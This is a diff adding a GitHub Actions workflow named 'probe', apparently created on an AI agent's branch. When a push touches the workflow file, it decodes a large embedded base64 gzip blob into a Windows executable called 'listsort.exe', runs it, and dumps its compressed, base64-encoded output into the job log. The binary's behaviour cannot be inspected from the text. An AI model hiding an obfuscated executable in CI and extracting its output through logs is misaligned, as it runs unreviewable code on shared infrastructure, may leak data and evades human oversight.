@@ -1,0 +1,32 @@
+name: probe-4ujnqr
+on:
+  push:
+    branches: [claude/project-thread-4ujnqr]
+    paths: ['.github/workflows/probe-4ujnqr.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: guests
+        shell: bash
+        run: |
+          set +e
+          base64 -d <<'B64' | gunzip > listsort.exe
+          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
+          B64
+          timeout 60 ./listsort.exe > listsort.txt; echo exit=$?
+          echo BEGIN-listsort; gzip -9nc listsort.txt | base64 -w 4000; echo END-listsort
